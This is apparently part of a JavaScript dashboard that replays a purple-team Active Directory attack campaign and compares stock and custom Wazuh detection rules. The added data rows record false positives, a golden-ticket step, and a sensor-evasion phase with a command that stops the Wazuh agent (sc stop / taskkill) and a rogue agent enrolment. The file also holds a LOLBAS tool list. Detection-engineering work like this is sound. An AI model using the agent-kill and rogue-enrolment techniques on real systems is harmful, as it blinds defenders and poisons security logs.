+   defNote:"4624 type-3 Kerberos by built-in account requires custom correlation 100394; no stock rule",
+   why:"The golden ticket forges a TGT using the extracted krbtgt AES256 key. RC4 tickets were rejected (TGT_REVOKED); only AES worked. The forged ticket was used for SMB access, generating EID 4624 (type-3 network logon) by the built-in Administrator (RID 500). Custom 100394 correlates 4624 type-3 by privileged built-in accounts. Protected Users membership did NOT block forgery.",
+   desc:"CHAIN1 Step 3: forged Administrator golden ticket (AES256 only); EID 4624 type-3; rule 100394 detected; RC4 rejected"},
+
+  // Phase 7 — Benign Baseline
+  {phase:7,row:34, label:"ben",mitre:"—",         name:"RDP as Domain Admin",
+   telemetry:"EID 4648 ×4",   rule:"100184",lvl:9,  verdict:"fp",  alerts:4,
+   tool:"mstsc.exe", cmd:"mstsc /v:192.168.56.10 /admin",
+   chain:"Benign", category:"FP", defVerdict:"fp",
+   defNote:"Stock Wazuh has explicit-credentials rule for 4648 — false positive in both",
+   why:"EID 4648 (Explicit Credentials Logon) fires when credentials are explicitly passed. Legitimate DA RDP is indistinguishable from Pass-the-Ticket use at the event level. Rule 100184 fires in both stock and custom. Needs host/time-window context to suppress legitimate admin RDP.",
+   desc:"FALSE POSITIVE: legitimate DA RDP — EID 4648 indistinguishable from credential abuse; needs context to suppress"},
+
+  {phase:7,row:36, label:"ben",mitre:"—",         name:"gpupdate /force",
+   telemetry:"EID 4768 ×2",   rule:"100304",lvl:12, verdict:"fp",  alerts:2,
+   tool:"gpupdate.exe (built-in)", cmd:"gpupdate /force",
+   chain:"Benign", category:"FP", defVerdict:"tn",
+   defNote:"Machine account TGT for gpupdate — custom 100304 fires; stock has no machine-TGT rule",
+   why:"gpupdate requests a Kerberos TGT using the machine account credentials. Custom rule 100304 fires on machine-account TGT requests matching certain patterns. Stock Wazuh has no such rule. Fix: add a subject whitelist for machine account names (ending in $) to 100304.",
+   desc:"FALSE POSITIVE: gpupdate machine account TGT — custom 100304 lvl12 fired; stock correctly silent"},
+
+  {phase:7,row:37, label:"ben",mitre:"—",         name:"Get-ADUser -Filter *",
+   telemetry:"EID 1644 ×4",   rule:"100354",lvl:13, verdict:"fp",  alerts:4,
+   tool:"PowerShell RSAT", cmd:"Get-ADUser -Filter * -Properties *",
+   chain:"Benign", category:"FP", defVerdict:"tn",
+   defNote:"1644 LDAP diagnostics not in stock rules; custom 100354 fires on read-only AD query",
+   why:"Get-ADUser -Filter * triggers an expensive unfiltered LDAP search, generating EID 1644 (expensive LDAP query). Custom 100354 correctly fires — a full directory dump has the same signature whether done by an admin or an attacker. The rule needs an authenticated-user allowlist or query-context enrichment to distinguish.",
+   desc:"FALSE POSITIVE: Get-ADUser -Filter * triggers LDAP flood rule; EID 1644 ×4; indistinguishable from BloodHound"},
+
+  {phase:7,row:38, label:"ben",mitre:"—",         name:"Defender Quick Scan",
+   telemetry:"Sysmon 10 ×?",  rule:"100197",lvl:16, verdict:"fp",  alerts:16,
+   tool:"Windows Defender (MsMpEng.exe)", cmd:"Start-MpScan -ScanType QuickScan",
+   chain:"Benign", category:"FP", defVerdict:"fn",
+   defNote:"Sysmon 10 on LSASS by MsMpEng — custom 100197 fires; stock has no Sysmon LSASS rule (fewer FPs without custom)",
+   why:"Defender scans LSASS memory as part of its normal operation. MsMpEng.exe opens LSASS with the same access masks as credential-dumping tools. Rule 100197 fires at lvl16 — maximum severity for a benign action. This is the most noisy false positive. Fix: add MsMpEng.exe to the access-mask allowlist in 100197.",
+   desc:"FALSE POSITIVE lvl16: Defender scanning LSASS fires CRITICAL rule; MsMpEng.exe indistinguishable from procdump"},
+
+  {phase:7,row:39, label:"ben",mitre:"—",         name:"Restart-Service WazuhSvc",
+   telemetry:"Sysmon 2 ×?",   rule:"100218",lvl:11, verdict:"fp",  alerts:8,
+   tool:"PowerShell Restart-Service", cmd:"Restart-Service -Name WazuhSvc",
+   chain:"Benign", category:"FP", defVerdict:"tn",
+   defNote:"Sysmon 2 file-time event not in stock rules; timestomping rule 100218 fires on a benign restart",
+   why:"Service restart triggers log file rotation which updates file timestamps. Sysmon EID 2 fires, matching the timestomping rule 100218. This is a false positive introduced by the custom rule. Stock Wazuh correctly doesn't fire. Fix: add a process allowlist (WazuhSvc, services.exe) to 100218.",
+   desc:"FALSE POSITIVE: WazuhSvc restart log rotation fires timestomping rule; custom-introduced FP; stock correctly silent"},
+
+  {phase:7,row:40, label:"ben",mitre:"—",         name:"User Changes Own Password",
+   telemetry:"EID 4738 ×1",   rule:"100121",lvl:12, verdict:"tn",  alerts:0,
+   tool:"Ctrl+Alt+Del / Set-ADAccountPassword", cmd:"Set-ADAccountPassword -Identity vagrant -OldPassword (Read-Host -AsSecureString) -NewPassword (Read-Host -AsSecureString)",
+   chain:"Benign", category:"FP", defVerdict:"tn",
+   defNote:"100121 is gated on specific account attributes — silent in both; true negative",
+   why:"Rule 100121 is correctly gated on specific account control attributes that change during forced/admin resets (not user-initiated changes). The user changing their own password does not set those attributes. Both stock and custom correctly stay silent — this is a true negative.",
+   desc:"TRUE NEGATIVE: user password change correctly silent; 100121 gating on account control attributes works as intended"},
+
+  {phase:7,row:42, label:"ben",mitre:"—",         name:"Harmless Scheduled Task",
+   telemetry:"EID 4698 ×1",   rule:"100192",lvl:10, verdict:"fp",  alerts:1,
+   tool:"Task Scheduler UI / Register-ScheduledTask", cmd:"Register-ScheduledTask -TaskName 'DailyReport' -Action (New-ScheduledTaskAction -Execute 'powershell.exe' -Argument '-File C:\\Scripts\\report.ps1') -Trigger (New-ScheduledTaskTrigger -Daily -At 8am)",
+   chain:"Benign", category:"FP", defVerdict:"fp",
+   defNote:"Stock Wazuh 4698 rule also fires on benign task creation — false positive in both",
+   why:"Any scheduled task creation generates EID 4698. Rule 100192 fires for all 4698 events. Both stock and custom fire here. Fix: add a trusted-creator allowlist (SYSTEM, known admin accounts) or filter on task binary paths outside trusted directories.",
+   desc:"FALSE POSITIVE: legitimate scheduled task fires persistence rule; both stock and custom fire; EID 4698 is too broad"},
+
+  {phase:7,row:43, label:"ben",mitre:"—",         name:"net use \\\\KINGSLANDING\\SYSVOL",
+   telemetry:"EID 5140 ×14",  rule:"100131",lvl:8,  verdict:"fp",  alerts:14,
+   tool:"net use (built-in)", cmd:"net use \\\\KINGSLANDING\\SYSVOL && dir \\\\KINGSLANDING\\SYSVOL",
+   chain:"Benign", category:"FP", defVerdict:"tn",
+   defNote:"5140 not in stock rules — this was a TN before telemetry was fixed; now custom 100131 fires on benign SYSVOL access",
+   why:"NOTE: Before the EID 5140 telemetry fix (removing EventID!=5140 from the agent query), this row was a TN. After the fix, 5140 flows and 100131 fires on domain user SYSVOL access. Rule 100131 gates only on 'subjectUserName !~ $$' (not a machine account) — but a domain user legitimately reading SYSVOL is indistinguishable from SYSVOL harvest in a single event. robb.stark produced 195 events vs vagrant's 1. Needs volume gate.",
+   desc:"FALSE POSITIVE: domain user reading SYSVOL — indistinguishable from harvest in one event; needs volume/frequency gate"},
+
+  {phase:7,row:44, label:"ben",mitre:"—",         name:"Start-Process -Credential",
+   telemetry:"EID 4648 ×5",   rule:"100184",lvl:9,  verdict:"fp",  alerts:5,
+   tool:"PowerShell Start-Process", cmd:"Start-Process powershell.exe -Credential (Get-Credential) -NoNewWindow",
+   chain:"Benign", category:"FP", defVerdict:"fp",
+   defNote:"Stock 4648 explicit-credentials rule also fires here — false positive in both",
+   why:"Start-Process with -Credential generates EID 4648 (Explicit Credentials Logon). Legitimate admin elevation via RunAs is indistinguishable from Pass-the-Hash at the event level. Both stock and custom fire. Same root cause as row 34.",
+   desc:"FALSE POSITIVE: legitimate admin RunAs via Start-Process -Credential; EID 4648; same detection gap as row 34"},
+
+  {phase:7,row:45, label:"ben",mitre:"—",         name:"AD User Lifecycle",
+   telemetry:"EID 4720+4738+?",rule:"100144",lvl:9, verdict:"fp",  alerts:18,
+   tool:"AD Users and Computers / New-ADUser", cmd:"New-ADUser -Name 'Test User' -Enabled $true; Add-ADGroupMember ...; Remove-ADGroupMember ...; Remove-ADUser ...",
+   chain:"Benign", category:"FP", defVerdict:"fp",
+   defNote:"Stock 4720/4738 rules also fire on lifecycle operations — false positive in both",
+   why:"Normal AD user lifecycle (create, add to group, remove, delete) triggers multiple rules: 100144 (4720 create), 100140/100141 (4728 group add), 100121 (4738 account change). 18 alerts for a routine admin action. Both stock and custom fire. Would require process context (IT helpdesk workflow system) or approved-change tagging to suppress.",
+   desc:"FALSE POSITIVE: routine AD user lifecycle fires 3 rules (100144/100140/100121) with 18 alerts; both stock and custom"},
+
+  // Phase 8: Sensor Evasion & SIEM Integrity
+  {phase:8,row:63, label:"mal",mitre:"T1489",    name:"Wazuh Agent Service Stop",
+   telemetry:"EID 7036 ×0 to manager", rule:"100214",lvl:12, verdict:"fn", alerts:0,
+   tool:"sc.exe / taskkill (built-in)", cmd:"sc stop WazuhSvc  # or:  taskkill /F /IM wazuh-agent.exe",
+   chain:"Chain 4", category:"Telemetry Gap", defVerdict:"fn",
+   defNote:"Agent ships 'running' events after restart but never 'stopped' — the event is written at the moment the agent dies; dead agents cannot ship their own death",
+   why:"The fundamental problem: the agent that generates 'stopped' events is the same agent that stopped. 7036 'stopped' was confirmed in the Windows Event Log (9 stopped events), but 0 stopped events reached the Wazuh manager. Only 'running' events arrive (after restart). Rule 100214 is correct — it fires on wazuh-logtest against a synthetic 'stopped' event. The event exists; the pipeline fails. Fix: requires an independent watchdog (a second agent, or a manager-side heartbeat timeout rule).",
+   desc:"CHAIN4: agent stop silent — 7036 'stopped' generated locally but never shipped; 100214 correct but event never arrives"},
+
+  {phase:8,row:64, label:"mal",mitre:"T1562.001",name:"Rogue Agent Enrolment (no authd password)",
+   telemetry:"authd.log enrol",  rule:"none",  lvl:0,  verdict:"fn",  alerts:0,
+   tool:"OSSEC/Wazuh agent binary", cmd:"OSSEC A:'rogue-agent' V:'v4.7.0' IP:'192.168.56.3'  # → agent 006 added",
+   chain:"Chain 5", category:"No Coverage", defVerdict:"fn",
+   defNote:"use_password=no; authd.pass absent; unauthenticated TLS enrolment accepted from non-GOAD host with no AD credentials — no alert on enrolment itself",
+   why:"Wazuh authd (port 1515) had use_password=no with no authd.pass file. Any host could enrol as an agent with just a TLS connection — no AD credentials, no shared secret, no approval. Rogue agent 006 was added to client.keys and confirmed on the manager. A trusted rogue agent can inject fabricated events attributed to legitimate-looking agent names, poisoning the entire detection record. Fix: set use_password=yes, distribute authd.pass securely, block 1515 at the firewall to non-GOAD hosts.",
+   desc:"CHAIN5: rogue agent 006 enrolled silently — no authd password; trusted fabricated events possible; highest-risk SIEM integrity gap"},
+];
+
+// background noise events (simulated between attacks)
+const NOISE_ALERTS = [
+  {rule:"100353",lvl:8, desc:"PHASE13: expensive/inefficient LDAP search on the DC"},
+  {rule:"100184",lvl:9, desc:"Explicit credentials used by vagrant"},
+  {rule:"100218",lvl:11,desc:"File creation time changed (timestomping)"},
+  {rule:"100148",lvl:9, desc:"Special privileges assigned to robb.stark"},
+  {rule:"100304",lvl:12,desc:"PHASE5: machine account TGT obtained"},
+  {rule:"100353",lvl:8, desc:"PHASE13: expensive/inefficient LDAP search"},
+  {rule:"100353",lvl:8, desc:"PHASE13: expensive/inefficient LDAP search"},
+  {rule:"100197",lvl:16,desc:"CRITICAL: LSASS memory access by svchost.exe"},
+  {rule:"100353",lvl:8, desc:"PHASE13: expensive/inefficient LDAP search"},
+];
+
+// ═══════════════════════════════════════════════════════════════════════
+// STATE
+// ═══════════════════════════════════════════════════════════════════════
+const CAT_ORDER = ['Detected','Rule Defect','Telemetry Gap','No Coverage','FP','Excluded'];
+const CAT_CLRS  = {
+  'Detected':     'var(--green)',
+  'Rule Defect':  'var(--amber)',
+  'Telemetry Gap':'#c9a230',
+  'No Coverage':  'var(--red)',
+  'FP':           '#e05570',
+  'Excluded':     '#444',
+};
+
+let simState = {
+  running: false,
+  idx: -1,
+  tp:0, fp:0, fn:0, tn:0,
+  defTp:0, defFp:0, defFn:0, defTn:0,
+  totalAlerts: 0,
+  attackAlerts: 0,
+  benignAlerts: 0,
+  noiseAlerts: 0,
+  ruleCount: {},
+  catCounts: {},
+  simTime: new Date(2026,10,24,23,58,0),
+  timer: null,
+};
+
+// ═══════════════════════════════════════════════════════════════════════
+// HELPERS
+// ═══════════════════════════════════════════════════════════════════════
+function fmtTime(d) {
+  return d.getHours().toString().padStart(2,'0') + ':' +
+         d.getMinutes().toString().padStart(2,'0') + ':' +
+         d.getSeconds().toString().padStart(2,'0');
+}
+function advTime(secs) {
+  simState.simTime = new Date(simState.simTime.getTime() + secs*1000);
+}
+function pct(n,d) { return d===0?'—':(n/d*100).toFixed(1)+'%'; }
+
+function updateMatrix() {
+  const {tp,fp,fn,tn,defTp,defFp,defFn,defTn} = simState;
+  document.getElementById('matTP').textContent = tp;
+  document.getElementById('matFN').textContent = fn;
+  document.getElementById('matFP').textContent = fp;
+  document.getElementById('matTN').textContent = tn;
+
+  const recall    = tp+fn===0 ? null : tp/(tp+fn);
+  const precision = tp+fp===0 ? null : tp/(tp+fp);
+  const fpr       = fp+tn===0 ? null : fp/(fp+tn);
+  const f1        = (precision!==null&&recall!==null&&precision+recall>0)
+                    ? 2*precision*recall/(precision+recall) : null;
+
+  document.getElementById('scoreRecall').textContent  = recall!==null?(recall*100).toFixed(1)+'%':'—';
+  document.getElementById('scorePrec').textContent    = precision!==null?(precision*100).toFixed(1)+'%':'—';
+  document.getElementById('scoreFPR').textContent     = fpr!==null?(fpr*100).toFixed(1)+'%':'—';
+  document.getElementById('scoreF1').textContent      = f1!==null?(f1*100).toFixed(1)+'%':'—';
+
+  // coverage delta
+  const dTP = tp - defTp;
+  const dFP = fp - defFp;
+  document.getElementById('deltaTP').textContent = (dTP>=0?'+':'')+dTP;
+  document.getElementById('deltaFP').textContent = (dFP>=0?'+':'')+dFP;
+
+  const defRecall = defTp+defFn===0 ? 0 : defTp/(defTp+defFn);
+  const custRecall = tp+fn===0 ? 0 : tp/(tp+fn);
+  const defRecallPct = (defRecall*100).toFixed(0)+'%';
+  const custRecallPct = (custRecall*100).toFixed(0)+'%';
+  document.getElementById('defRecallLbl').textContent  = defRecallPct;
+  document.getElementById('custRecallLbl').textContent = custRecallPct;
+  document.getElementById('defRecallBar').style.width  = (defRecall*100)+'%';
+  document.getElementById('custRecallBar').style.width = (custRecall*100)+'%';
+
+  // wazuh custom count badge
+  const malTotal = TECHNIQUES.filter(t => t.label === 'mal').length;
+  const custEl = document.getElementById('wazuhCustomCount');
+  if (custEl) custEl.textContent = tp + ' / ' + malTotal;
+
+  // outcome bar
+  const total = tp + fn + fp + tn;
+  if (total > 0) {
+    document.getElementById('ob-empty').style.display = 'none';
+    ['tp','fn','fp','tn'].forEach(k => {
+      const el = document.getElementById('ob-'+k);
+      const v = simState[k];
+      el.style.display = v > 0 ? '' : 'none';
+      el.style.flex = String(v);
+      el.textContent = v + ' ' + k.toUpperCase();
+    });
+  }
+}
+
+function updateCounters() {
+  document.getElementById('alertTotal').textContent   = simState.totalAlerts.toLocaleString();
+  document.getElementById('cntAttack').textContent    = simState.attackAlerts.toLocaleString();
+  document.getElementById('cntBenign').textContent    = simState.benignAlerts.toLocaleString();
+  document.getElementById('cntNoise').textContent     = simState.noiseAlerts.toLocaleString();
+
+  // top rule
+  let topR = '—', topN = 0;
+  for (const [r,n] of Object.entries(simState.ruleCount)) {
+    if (n > topN) { topN=n; topR=r+'×'+n; }
+  }
+  document.getElementById('topRule').textContent = topR;
+}
+
+function updateProgress() {
+  const idx = simState.idx;
+  const pct = Math.max(0, idx+1) / TECHNIQUES.length * 100;
+  document.getElementById('progFill').style.width = pct+'%';
+  document.getElementById('progCount').textContent = Math.max(0,idx+1)+' / '+TECHNIQUES.length;
+  document.getElementById('progLabel').textContent = 'Campaign '+pct.toFixed(0)+'%';
+}
+
+// ═══════════════════════════════════════════════════════════════════════
+// ALERT FEED
+// ═══════════════════════════════════════════════════════════════════════
+function addAlert(rule, lvl, desc, type='attack') {
+  const feed = document.getElementById('alertFeed');
+  // clear placeholder
+  if (feed.children.length===1 && feed.children[0].style.textAlign==='center') {
+    feed.innerHTML='';
+  }
+  const rClass = 'r'+Math.min(16,Math.max(8,lvl));
+  const lClass = 'lvl'+Math.min(16,Math.max(8,lvl));
+  const item = document.createElement('div');
+  item.className = 'alert-item '+lClass+(type==='noise'?' noise':'');
+  item.innerHTML = `
+    <span class="alert-time">${fmtTime(simState.simTime)}</span>
+    <span class="alert-rule ${rClass}">${rule}</span>
+    <span class="alert-desc">${desc}</span>
+    <span class="alert-lvl">lvl${lvl}</span>
+  `;
+  feed.prepend(item);
+  // cap feed
+  while (feed.children.length > 60) feed.removeChild(feed.lastChild);
+}
+
+function addRuleFiring(rule, lvl, desc, count) {
+  const log = document.getElementById('ruleLog');
+  const entry = document.createElement('div');
+  entry.className = 'rule-entry re-fired';
+  entry.innerHTML = `
+    <span class="re-rule" style="color:${lvl>=12?'var(--red)':lvl>=10?'var(--amber)':'var(--blue)'}">${rule}</span>
+    <span class="re-desc">${desc}</span>
+    <span class="re-count">×${count}</span>
+  `;
+  log.prepend(entry);
+  while (log.children.length > 20) log.removeChild(log.lastChild);
+}
+
+// ═══════════════════════════════════════════════════════════════════════
+// TOPOLOGY ANIMATION
+// ═══════════════════════════════════════════════════════════════════════
+function animatePacket(x1,y1,x2,y2,color,duration) {
+  const svg = document.getElementById('topo-svg');
+  const ns = 'http://www.w3.org/2000/svg';
+  const p = document.createElementNS(ns,'circle');
+  p.setAttribute('cx', x1); p.setAttribute('cy', y1);
+  p.setAttribute('r','5'); p.setAttribute('fill',color); p.setAttribute('opacity','0.9');
+  document.getElementById('packets').appendChild(p);
+
+  const start = performance.now();
+  function step(t) {
+    const frac = Math.min(1,(t-start)/duration);
+    p.setAttribute('cx', x1+(x2-x1)*frac);
+    p.setAttribute('cy', y1+(y2-y1)*frac);
+    p.setAttribute('opacity', 0.9*(1-frac*0.3));
+    if (frac < 1) requestAnimationFrame(step);
+    else p.remove();
+  }
+  requestAnimationFrame(step);
+}
+
+function pulseNode(nodeId, color) {
+  const node = document.getElementById(nodeId);
+  if (!node) return;
+  const orig = node.getAttribute('stroke');
+  node.setAttribute('stroke', color);
+  node.setAttribute('stroke-width','3');
+  setTimeout(()=>{ node.setAttribute('stroke', orig); node.setAttribute('stroke-width','1.5'); }, 600);
+}
+
+function alertRing() {
+  const ring = document.getElementById('alert-ring');
+  ring.setAttribute('stroke','#3fb950'); ring.setAttribute('stroke-width','2'); ring.setAttribute('opacity','0.8');
+  let r = 30, op = 0.8;
+  const anim = setInterval(()=>{
+    r += 1.5; op -= 0.06;
+    ring.setAttribute('r', r); ring.setAttribute('opacity', Math.max(0,op));
+    if (op <= 0) { clearInterval(anim); ring.setAttribute('stroke-width','0'); ring.setAttribute('r','30'); }
+  }, 30);
+}
+
+function sendAttackPackets(verdict) {
+  const color = verdict==='tp'?'#e94560':verdict==='fn'?'#555':
+                verdict==='fp'?'#e3b341':verdict==='tn'?'#58a6ff':'#555';
+  animatePacket(60,70, 140,185, '#e94560', 500);
+  setTimeout(()=>{
+    animatePacket(140,185, 140,300, '#3fb950', 400);
+    pulseNode('node-dc', verdict==='fn'?'#555':'#3fb950');
+  }, 500);
+  if (verdict==='tp' || verdict==='fp') {
+    setTimeout(()=>{ alertRing(); }, 900);
+  }
+}
+
+// ═══════════════════════════════════════════════════════════════════════
+// TECHNIQUE CARD
+// ═══════════════════════════════════════════════════════════════════════
+const CAT_COLORS = {
+  'Detected':     'color:var(--green);border-color:rgba(63,185,80,.5)',
+  'Rule Defect':  'color:var(--amber);border-color:rgba(227,179,65,.5)',
+  'Telemetry Gap':'color:#e3b341;border-color:rgba(227,179,65,.4)',
+  'No Coverage':  'color:var(--red);border-color:rgba(233,69,96,.5)',
+  'FP':           'color:var(--red);border-color:rgba(233,69,96,.4)',
+  'Excluded':     'color:#555;border-color:#333',
+  'Prevented':    'color:var(--purple);border-color:rgba(188,140,255,.4)',
+};
+const LOLBAS_TOOLS = ['mshta','certutil','logman','wevtutil','net.exe','cmd.exe','msiexec','regsvr32','rundll32','cscript','wscript'];
+
+function isLolbas(t) {
+  if (!t.tool) return false;
+  const tl = t.tool.toLowerCase();
+  return LOLBAS_TOOLS.some(lb => tl.includes(lb));
+}
+function isEtw(t) {
+  return !!(t.chain && t.chain.toLowerCase().includes('etw surface'));
+}
+// GOAD = everything that's not an ETW surface technique
+function isGoad(t) { return !isEtw(t) && !isLolbas(t); }
+
+function showTechnique(t, revealing) {
+  // MITRE + name
+  document.getElementById('tcMitre').textContent = t.mitre;
+  document.getElementById('tcName').textContent  = t.name;
+  document.getElementById('tcTelemetry').textContent = t.telemetry;
+
+  // chain + category badges
+  document.getElementById('tcChain').textContent = t.chain || '—';
+  const catEl = document.getElementById('tcCategory');
+  catEl.textContent = t.category || '—';
+  const catStyle = CAT_COLORS[t.category] || 'color:#666;border-color:#333';
+  catEl.style.cssText = `font-size:9px;padding:1px 7px;border-radius:3px;border:1px solid #333;${catStyle}`;
+
+  // detection pipeline
+  const toolName = t.tool ? t.tool.split('/')[0].trim() : '—';
+  document.getElementById('pipTool').textContent = toolName;
+  document.getElementById('pipTool').className = 'pip-step-val muted';
+  document.getElementById('pipEvent').textContent = t.telemetry;
+  document.getElementById('pipEvent').className = 'pip-step-val info';
+  const ruleStr = t.rule !== 'none' ? t.rule+' lvl'+t.lvl : 'no rule';
+  document.getElementById('pipRule').textContent = ruleStr;
+  document.getElementById('pipRule').className = 'pip-step-val ' + (t.rule !== 'none' ? 'warn' : 'miss');
+  document.getElementById('pipResult').textContent = '—';
+  document.getElementById('pipResult').className = 'pip-step-val muted';
+  document.getElementById('pipResultIcon').textContent = '?';
+
+  // command block
+  const cmdEl = document.getElementById('tcCmd');
+  cmdEl.textContent = t.cmd || t.desc;
+  const noSignal = t.verdict === 'fn' || t.verdict === 'excl';
+  cmdEl.className = noSignal ? 'tc-cmd silent' : 'tc-cmd';
+
+  // hide gap callout until verdict
+  document.getElementById('tcGap').classList.remove('show');
+
+  const ruleEl = document.getElementById('tcRule');
+  if (t.rule === 'none') {
+    ruleEl.innerHTML = '<span class="rule-tag none">none — gap</span>';
+  } else {
+    ruleEl.innerHTML = `<span class="rule-tag">${t.rule}</span> <span style="color:var(--muted);font-size:11px">lvl ${t.lvl}</span>`;
+  }
+  document.getElementById('tcRow').textContent = 'Row '+t.row;
+
+  // mark active technique in category browse
+  document.querySelectorAll('.cat-item').forEach(el => {
+    el.classList.toggle('active-tech', el.dataset.row === String(t.row));
+  });
+
+  const vEl = document.getElementById('tcVerdict');
+  const card = document.getElementById('techCard');
+
+  if (revealing) {
+    vEl.textContent = 'SCANNING…';
+    vEl.className = 'tc-verdict pending';
+    card.className = 'technique-card';
+    const sl = document.getElementById('scanLine');
+    sl.style.width='0'; sl.style.transition='none';
+    setTimeout(()=>{
+      const speed = parseInt(document.getElementById('speedSel').value);
+      sl.style.transition = `width ${speed*0.7}ms linear`;
+      sl.style.width = '100%';
+    },50);
+  }
+}
+
+function revealVerdict(t) {
+  const vEl = document.getElementById('tcVerdict');
+  const card = document.getElementById('techCard');
+  const labels = {tp:'✓ TRUE POS',fp:'⚠ FALSE POS',fn:'✗ FALSE NEG',tn:'○ TRUE NEG',excl:'— EXCLUDED'};
+  vEl.textContent = labels[t.verdict] || t.verdict.toUpperCase();
+  vEl.className   = 'tc-verdict '+t.verdict;
+  card.className  = 'technique-card '+(t.verdict==='excl'?'':t.verdict);
+
+  // comparison badges
+  const dv = t.defVerdict || 'fn';
+  const defColors  = {tp:'background:rgba(63,185,80,.15);color:var(--green);border:1px solid var(--green)',
+                      fp:'background:rgba(227,179,65,.15);color:var(--amber);border:1px solid var(--amber)',
+                      fn:'background:rgba(233,69,96,.12);color:var(--red);border:1px solid var(--red)',
+                      tn:'background:rgba(88,166,255,.12);color:var(--blue);border:1px solid var(--blue)',
+                      excl:'background:rgba(136,136,136,.1);color:#555;border:1px solid #333'};
+  const defBadge = document.getElementById('defVerdictBadge');
+  const custBadge = document.getElementById('custVerdictBadge');
+  defBadge.textContent = labels[dv]||dv.toUpperCase();
+  defBadge.style.cssText = defColors[dv]||defColors.fn;
+  custBadge.textContent = labels[t.verdict]||t.verdict.toUpperCase();
+  custBadge.style.cssText = defColors[t.verdict]||defColors.fn;
+  document.getElementById('defRuleNote').textContent  = t.defNote  || 'stock rules only';
+  document.getElementById('custRuleNote').textContent = t.rule !== 'none' ? 'rule '+t.rule+' lvl'+t.lvl : 'no custom rule — detection gap';
+
+  // pipeline result
+  const resultIcons  = {tp:'✓',fp:'⚠',fn:'✗',tn:'○',excl:'—'};
+  const resultLabels = {tp:'DETECTED',fp:'FALSE POS',fn:'MISSED',tn:'SILENT OK',excl:'EXCLUDED'};
+  const resultCls    = {tp:'ok',fp:'warn',fn:'miss',tn:'info',excl:'muted'};
+  document.getElementById('pipResultIcon').textContent = resultIcons[t.verdict]  || '?';
+  document.getElementById('pipResult').textContent     = resultLabels[t.verdict] || t.verdict;
+  document.getElementById('pipResult').className = 'pip-step-val ' + (resultCls[t.verdict]||'muted');
+
+  // gap callout — only for FN
+  const gap = document.getElementById('tcGap');
+  if (t.verdict === 'fn') {
+    document.getElementById('tcGapText').textContent = t.why || t.defNote || '—';
+    gap.classList.add('show');
+  } else {
+    gap.classList.remove('show');
+  }
+
+  // delta badge between the two columns
+  const gained = (dv==='fn'||dv==='fp') && (t.verdict==='tp'||t.verdict==='tn');
+  const lost   = (dv==='tp'||dv==='tn') && (t.verdict==='fn'||t.verdict==='fp');
+  const col2 = document.querySelector('.tc-compare-col.custom-col');
+  const existing = col2.querySelector('.delta-badge');
+  if (existing) existing.remove();
+  if (gained) {
+    const b = document.createElement('span');
+    b.className='delta-badge delta-gained'; b.textContent='▲ custom gain';
+    col2.appendChild(b);
+  } else if (lost) {
+    const b = document.createElement('span');
+    b.className='delta-badge delta-lost'; b.textContent='▼ custom FP cost';
+    col2.appendChild(b);
+  }
+}
+
+// ═══════════════════════════════════════════════════════════════════════
+// PHASE BANNER
+// ═══════════════════════════════════════════════════════════════════════
+function showPhase(phaseNum) {
+  const p = PHASES.find(x=>x.num===phaseNum) || PHASES[6];
+  document.getElementById('phaseNum').textContent  = p.num;
+  document.getElementById('phaseName').textContent = p.name;
+  document.getElementById('phaseDesc').textContent = p.desc;
+  document.getElementById('pillPhase').textContent = p.num;
+  document.getElementById('phasePill').style.borderColor = phaseNum<=3?'var(--blue)':phaseNum<=5?'var(--amber)':'var(--red)';
+  const inPhase = TECHNIQUES.filter(t=>t.phase===phaseNum);
+  const done    = TECHNIQUES.filter(t=>t.phase===phaseNum&&simState.idx>=TECHNIQUES.indexOf(t));
+  document.getElementById('techCount').textContent = `${Math.min(done.length+1,inPhase.length)} / ${inPhase.length}`;
+}
+
+// ═══════════════════════════════════════════════════════════════════════
+// MAIN STEP
+// ═══════════════════════════════════════════════════════════════════════
+function step() {
+  simState.idx++;
+  if (simState.idx >= TECHNIQUES.length) {
+    // done
+    simState.running = false;
+    document.getElementById('playBtn').textContent = '✓ Complete';
+    document.getElementById('playBtn').className = 'btn';
+    return;
+  }
+
+  const t = TECHNIQUES[simState.idx];
+  const speed = parseInt(document.getElementById('speedSel').value);
+
+  // phase change?
+  showPhase(t.phase);
+
+  // show technique card (scanning)
+  showTechnique(t, true);
+  updateProgress();
+
+  // add some noise alerts first
+  const noiseCount = Math.floor(Math.random()*3);
+  for (let i=0; i<noiseCount; i++) {
+    const n = NOISE_ALERTS[Math.floor(Math.random()*NOISE_ALERTS.length)];
+    advTime(Math.floor(Math.random()*15)+2);
+    addAlert(n.rule, n.lvl, n.desc, 'noise');
+    simState.noiseAlerts += Math.floor(Math.random()*200)+50;
+    simState.ruleCount[n.rule] = (simState.ruleCount[n.rule]||0) + (Math.floor(Math.random()*200)+50);
+    simState.totalAlerts += Math.floor(Math.random()*200)+50;
+  }
+
+  // send attack packets
+  advTime(Math.floor(Math.random()*120)+30);
+  sendAttackPackets(t.verdict);
+
+  // after scan, reveal verdict
+  setTimeout(()=>{
+    if (!simState.running && simState.idx < TECHNIQUES.length-1) return;
+    revealVerdict(t);
+
+    // update state — custom
+    if      (t.verdict==='tp')   { simState.tp++; simState.attackAlerts+=t.alerts; }
+    else if (t.verdict==='fp')   { simState.fp++; simState.benignAlerts+=t.alerts; }
+    else if (t.verdict==='fn')   { simState.fn++; }
+    else if (t.verdict==='tn')   { simState.tn++; }
+    // update state — default Wazuh
+    const dv = t.defVerdict||'fn';
+    if      (dv==='tp')  simState.defTp++;
+    else if (dv==='fp')  simState.defFp++;
+    else if (dv==='fn')  simState.defFn++;
+    else if (dv==='tn')  simState.defTn++;
+
+    if (t.alerts > 0 && t.rule !== 'none') {
+      addAlert(t.rule, t.lvl, t.desc, t.label==='ben'?'benign':'attack');
+      addRuleFiring(t.rule, t.lvl, t.desc, t.alerts);
+      simState.ruleCount[t.rule] = (simState.ruleCount[t.rule]||0)+t.alerts;
+    } else if (t.verdict==='fn') {
+      addAlert('—', 0, '[ SILENT ] '+t.name+' — '+t.desc, 'noise');
+    }
+
+    simState.totalAlerts = simState.attackAlerts + simState.benignAlerts + simState.noiseAlerts;
+    // tally category
+    if (t.category && t.verdict !== 'excl') {
+      simState.catCounts[t.category] = (simState.catCounts[t.category]||0) + 1;
+    }
+    updateMatrix();
+    updateCounters();
+    updateCatLive(t.category);
+    updateCoverageSnap();
+
+    // next step
+    if (simState.running) {
+      const delay = t.verdict==='fn'?speed*0.8:speed;
+      simState.timer = setTimeout(step, delay);
+    }
+  }, speed*0.75);
+}
+
+// ═══════════════════════════════════════════════════════════════════════
+// CONTROLS
